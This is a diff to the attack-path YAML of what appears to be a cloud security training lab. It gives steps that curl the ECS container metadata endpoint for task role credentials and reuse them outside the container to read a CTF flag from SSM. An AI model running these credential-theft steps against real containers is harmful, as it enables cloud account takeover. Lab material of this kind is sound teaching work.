@@ -90,7 +90,7 @@ attackMap:
         - description: "Retrieve task role credentials from inside the container"
           command: "curl 169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI"
         - description: "Verify admin access using the extracted credentials (run outside container)"
-          command: "AWS_ACCESS_KEY_ID=<AccessKeyId> AWS_SECRET_ACCESS_KEY=<SecretAccessKey> AWS_SESSION_TOKEN=<Token> aws iam list-users"
+          command: "AWS_ACCESS_KEY_ID=<AccessKeyId> AWS_SECRET_ACCESS_KEY=<SecretAccessKey> AWS_SESSION_TOKEN=<Token> aws ssm get-parameter --name /pathfinding-labs/flags/ecs-006-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
